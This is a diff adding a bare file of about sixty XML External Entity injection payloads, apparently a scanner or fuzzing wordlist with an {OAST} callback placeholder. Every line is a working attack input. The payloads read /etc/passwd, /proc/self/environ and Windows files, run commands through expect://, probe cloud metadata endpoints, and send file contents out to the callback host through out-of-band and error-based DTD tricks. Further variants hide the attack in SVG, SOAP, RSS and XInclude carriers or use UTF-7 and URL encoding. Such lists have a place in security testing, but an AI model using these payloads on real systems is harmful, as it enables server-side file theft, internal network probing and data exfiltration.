@@ -1,0 +1,61 @@
+<?xml version="1.0"?><!DOCTYPE zq [<!ENTITY zq "xxezq">]><zq>&zq;</zq>
+<!DOCTYPE zq [<!ENTITY zq "xxezq">]><zq>&zq;</zq>
+<!DOCTYPE foo [<!ENTITY xxe "xxezq">]>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY a "xxe"><!ENTITY b "&a;zq">]><root>&b;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///proc/self/environ">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "/etc/passwd">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "expect://id">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "jar:http://{OAST}/x.zip!/x">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "netdoc:///etc/passwd">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe PUBLIC "zq" "file:///etc/passwd">]><root>&xxe;</root>
+<?xml version="1.0" encoding="UTF-16"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "http://{OAST}/">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "https://{OAST}/">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "http://127.0.0.1:80/">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % xxe SYSTEM "http://{OAST}/"> %xxe;]><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % xxe SYSTEM "http://{OAST}/evil.dtd"> %xxe;]><root/>
+<?xml version="1.0"?><!DOCTYPE root SYSTEM "http://{OAST}/evil.dtd"><root/>
+<?xml version="1.0"?><!DOCTYPE root PUBLIC "-//ZQ//EN" "http://{OAST}/evil.dtd"><root/>
+<!DOCTYPE root [<!ENTITY % xxe SYSTEM "http://{OAST}/"> %xxe;]>
+<!ENTITY % file SYSTEM "file:///etc/hostname"><!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://{OAST}/?x=%file;'>">%eval;%exfil;
+<!ENTITY % file SYSTEM "file:///etc/passwd"><!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">%eval;%error;
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd"><!ENTITY % ISOamso '<!ENTITY &#x25; file SYSTEM "file:///etc/passwd"><!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>">&#x25;eval;&#x25;error;'>%local_dtd;]><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % local_dtd SYSTEM "file:///usr/share/xml/fontconfig/fonts.dtd"><!ENTITY % expr 'aaa)><!ENTITY &#x25; file SYSTEM "file:///etc/passwd"><!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>">&#x25;eval;&#x25;error;<!ELEMENT aa (bb'>%local_dtd;]><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">%local_dtd;]><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % local_dtd SYSTEM "file:///usr/share/xml/fontconfig/fonts.dtd">%local_dtd;]><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % local_dtd SYSTEM "file:///usr/share/xml/scrollkeeper/dtds/scrollkeeper-omf.dtd">%local_dtd;]><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % local_dtd SYSTEM "file:///usr/share/sgml/docbook/xml-dtd-4.5/docbookx.dtd">%local_dtd;]><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % local_dtd SYSTEM "jar:file:///usr/share/java/tomcat-coyote.jar!/javax/servlet/resources/XMLSchema.dtd">%local_dtd;]><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % local_dtd SYSTEM "file:///C:/Windows/System32/wbem/xml/cim20.dtd">%local_dtd;]><root/>
+<xi:include xmlns:xi="http://www.w3.org/2001/XInclude" parse="text" href="file:///etc/passwd"/>
+<zq xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></zq>
+<zq xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include href="http://{OAST}/"/></zq>
+<?xml version="1.0" standalone="yes"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><svg width="128px" height="128px" xmlns="http://www.w3.org/2000/svg" version="1.1"><text font-size="16" x="0" y="16">&xxe;</text></svg>
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"><image xlink:href="http://{OAST}/"/></svg>
+<?xml version="1.0"?><!DOCTYPE soap:Envelope [<!ENTITY xxe SYSTEM "http://{OAST}/">]><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><zq>&xxe;</zq></soap:Body></soap:Envelope>
+<soap:Body><foo><![CDATA[<!DOCTYPE doc [<!ENTITY % dtd SYSTEM "http://{OAST}/"> %dtd;]><xxx/>]]></foo></soap:Body>
+<?xml version="1.0"?><?xml-stylesheet type="text/xsl" href="http://{OAST}/x.xsl"?><root/>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root><![CDATA[&xxe;]]></root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % start "<![CDATA["><!ENTITY % file SYSTEM "file:///etc/passwd"><!ENTITY % end "]]>"><!ENTITY % dtd SYSTEM "http://{OAST}/cdata.dtd">%dtd;]><root>&all;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "gopher://{OAST}/">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "ftp://{OAST}/">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "\\{OAST}\x">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file://{OAST}/x">]><root>&xxe;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "http://{OAST}/">]><root attr="&xxe;"/>
+<?xml version="1.0"?><!DOCTYPE root [<!ELEMENT root ANY><!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>
+<!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>
+<?xml version="1.0" encoding="UTF-7"?>+ADwAIQ-DOCTYPE root +AFs-+ADwAIQ-ENTITY xxe SYSTEM +ACI-http://{OAST}/+ACI-+AD4-+AF0-+AD4-+ADw-root+AD4-+ACY-xxe+ADs-+ADw-/root+AD4-
+%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C!DOCTYPE%20root%20%5B%3C!ENTITY%20xxe%20SYSTEM%20%22http%3A%2F%2F{OAST}%2F%22%3E%5D%3E%3Croot%3E%26xxe%3B%3C%2Froot%3E
+&lt;!DOCTYPE root [&lt;!ENTITY xxe SYSTEM "http://{OAST}/"&gt;]&gt;&lt;root&gt;&amp;xxe;&lt;/root&gt;
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY a "zq"><!ENTITY b "&a;&a;&a;&a;&a;">]><root>&b;</root>
+<!--?xml version="1.0" ?--><!DOCTYPE replace [<!ENTITY ent SYSTEM "file:///etc/hostname">]><userInfo><firstName>&ent;</firstName></userInfo>
+<?xml version="1.0"?><!DOCTYPE plist [<!ENTITY xxe SYSTEM "http://{OAST}/">]><plist version="1.0"><string>&xxe;</string></plist>
+<?xml version="1.0"?><!DOCTYPE rss [<!ENTITY xxe SYSTEM "http://{OAST}/">]><rss version="2.0"><channel><title>&xxe;</title></channel></rss>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY xxe SYSTEM "http://{OAST}/">]><x:xmpmeta xmlns:x="adobe:ns:meta/">&xxe;</x:xmpmeta>
